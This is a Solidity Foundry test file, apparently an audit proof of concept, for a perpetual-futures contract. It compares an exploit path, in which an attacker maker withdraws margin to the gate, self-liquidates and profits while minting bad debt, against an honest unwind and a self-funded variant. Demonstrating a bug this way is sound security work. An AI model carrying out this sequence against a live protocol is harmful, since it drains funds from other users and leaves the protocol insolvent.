@@ -1,0 +1,249 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+
+/// Head-to-head: identical price path, identical maker. One path self-liquidates (exploit),
+/// the other unwinds honestly. Difference isolates the accounting bug from market PnL.
+contract MakerFullLiqEcon2 is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+
+    address public immutable ATTACKER = makeAddr("ATTACKER");
+    address public immutable HELPER = makeAddr("HELPER");
+
+    int24 public constant H_LOWER = 30000;
+    int24 public constant H_UPPER = 48000;
+    uint128 public constant H_LIQ = 2e9;
+    uint128 public constant H_MARGIN = 20000e6;
+
+    int24 public constant A_LOWER = 39000;
+    int24 public constant A_UPPER = 39090;
+    uint128 public constant A_LIQ = 1.4e9;
+
+    uint256 public helperId;
+    uint256 public attackerId;
+    uint256 public shorterN;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        deal(USDC, HELPER, H_MARGIN);
+        vm.startPrank(HELPER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        helperId = perp.openMaker(
+            OpenMakerParams({
+                holder: HELPER,
+                margin: H_MARGIN,
+                tickLower: H_LOWER,
+                tickUpper: H_UPPER,
+                liquidity: H_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    function _amm() internal view returns (uint256) {
+        (,, uint256 ammPrice,) = perp.poolState();
+        return ammPrice * 1e6 / Q96;
+    }
+
+    function _push(int256 perps) internal returns (uint256 id, address who) {
+        who = address(uint160(0xBEEF0000 + shorterN++));
+        uint128 m = uint128(uint256(perps < 0 ? -perps : perps)) * 60 / 1e6 * 1e6 / 2;
+        if (m < 20e6) m = 20e6;
+        deal(USDC, who, m);
+        vm.startPrank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        id = perp.openTaker(OpenTakerParams({holder: who, margin: m, perpDelta: perps, amt1Limit: 0}));
+        vm.stopPrank();
+    }
+
+    function _openAttacker() internal returns (uint256 U) {
+        deal(USDC, ATTACKER, 100000e6);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        attackerId = perp.openMaker(
+            OpenMakerParams({
+                holder: ATTACKER,
+                margin: 50000e6,
+                tickLower: A_LOWER,
+                tickUpper: A_UPPER,
+                liquidity: A_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+        U = uint256(uint128(-position(perp, attackerId).delta.amount1()));
+    }
+
+    function _maxWithdraw() internal returns (uint128 best) {
+        uint128 lo = 0;
+        uint128 hi = position(perp, attackerId).margin;
+        for (uint256 i = 0; i < 40; i++) {
+            uint128 mid = (lo + hi) / 2;
+            if (mid == lo) break;
+            uint256 snap = vm.snapshotState();
+            vm.prank(ATTACKER);
+            (bool ok,) = address(perp).call(
+                abi.encodeCall(
+                    perp.adjustMaker,
+                    (
+                        AdjustMakerParams({
+                            posId: attackerId,
+                            marginDelta: -int128(mid),
+                            liquidityDelta: 0,
+                            amt0Limit: 0,
+                            amt1Limit: 0
+                        })
+                    )
+                )
+            );
+            vm.revertToState(snap);
+            if (ok) {
+                lo = mid;
+                best = mid;
+            } else {
+                hi = mid;
+            }
+        }
+    }
+
+    /// EXPLOIT PATH: withdraw to the 0.9 gate, nudge, self-liquidate, dump the free perp leg.
+    function test_A_exploitPath() public {
+        uint256 bal0 = USDC.balanceOf(ATTACKER);
+        uint256 U = _openAttacker();
+        bal0 = 100000e6;
+        _push(-3e6);
+        uint128 w = _maxWithdraw();
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: attackerId, marginDelta: -int128(w), liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        uint256 atRisk = bal0 - USDC.balanceOf(ATTACKER);
+        _push(-0.2e6);
+
+        uint128 L = makerDetails(perp, attackerId).liquidity;
+        uint128 bd0 = perp.solvencyState().badDebt;
+        vm.prank(ATTACKER);
+        perp.liquidateMaker(attackerId, ATTACKER, L);
+        Position memory z = position(perp, attackerId);
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: attackerId,
+                marginDelta: 0,
+                perpDelta: -int256(int128(z.delta.amount0())),
+                amt1Limit: 0
+            })
+        );
+        int256 pnl = int256(USDC.balanceOf(ATTACKER)) - int256(bal0);
+        console2.log("EXPLOIT: U", U, "capital", atRisk);
+        console2.log("EXPLOIT: badDebt minted", perp.solvencyState().badDebt - bd0);
+        console2.log("EXPLOIT: pnl (signed)", pnl);
+        console2.log("EXPLOIT: pnl bps of U", pnl * 10000 / int256(U));
+    }
+
+    /// HONEST PATH: identical maker, identical price path, no withdrawal-to-the-gate,
+    /// unwind through adjustMaker (conversion) then close the taker.
+    function test_B_honestPath() public {
+        uint256 bal0 = 100000e6;
+        uint256 U = _openAttacker();
+        _push(-3e6);
+        _push(-0.2e6);
+
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: attackerId,
+                marginDelta: 0,
+                liquidityDelta: -int128(A_LIQ),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        Position memory z = position(perp, attackerId);
+        console2.log("HONEST: converted margin", z.margin);
+        console2.log("HONEST: perp leg", uint256(uint128(z.delta.amount0())));
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: attackerId,
+                marginDelta: 0,
+                perpDelta: -int256(int128(z.delta.amount0())),
+                amt1Limit: 0
+            })
+        );
+        int256 pnl = int256(USDC.balanceOf(ATTACKER)) - int256(bal0);
+        console2.log("HONEST: U", U);
+        console2.log("HONEST: pnl (signed)", pnl);
+        console2.log("HONEST: pnl bps of U", pnl * 10000 / int256(U));
+    }
+
+    /// SELF-FUNDED: attacker also pays for the price move themselves (short taker),
+    /// then unwinds everything. No third-party flow assumed.
+    function test_C_selfFunded() public {
+        uint256 bal0 = 100000e6;
+        uint256 U = _openAttacker();
+
+        // attacker's own short pushes price through their range
+        deal(USDC, ATTACKER, 100000e6);
+        vm.startPrank(ATTACKER);
+        uint256 shortId =
+            perp.openTaker(OpenTakerParams({holder: ATTACKER, margin: 100e6, perpDelta: -3.2e6, amt1Limit: 0}));
+        vm.stopPrank();
+
+        uint128 w = _maxWithdraw();
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: attackerId, marginDelta: -int128(w), liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+
+        uint128 L = makerDetails(perp, attackerId).liquidity;
+        uint128 bd0 = perp.solvencyState().badDebt;
+        vm.prank(ATTACKER);
+        try perp.liquidateMaker(attackerId, ATTACKER, L) {}
+        catch {
+            console2.log("SELFFUNDED: not liquidatable");
+            return;
+        }
+        Position memory z = position(perp, attackerId);
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: attackerId,
+                marginDelta: 0,
+                perpDelta: -int256(int128(z.delta.amount0())),
+                amt1Limit: 0
+            })
+        );
+        // close the short
+        Position memory sp = position(perp, shortId);
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: shortId,
+                marginDelta: 0,
+                perpDelta: -int256(int128(sp.delta.amount0())),
+                amt1Limit: type(uint256).max
+            })
+        );
+        int256 pnl = int256(USDC.balanceOf(ATTACKER)) - int256(bal0 + 100000e6);
+        console2.log("SELFFUNDED: U", U);
+        console2.log("SELFFUNDED: badDebt minted", perp.solvencyState().badDebt - bd0);
+        console2.log("SELFFUNDED: pnl (signed)", pnl);
+        console2.log("SELFFUNDED: pnl bps of U", pnl * 10000 / int256(U));
+    }
+}
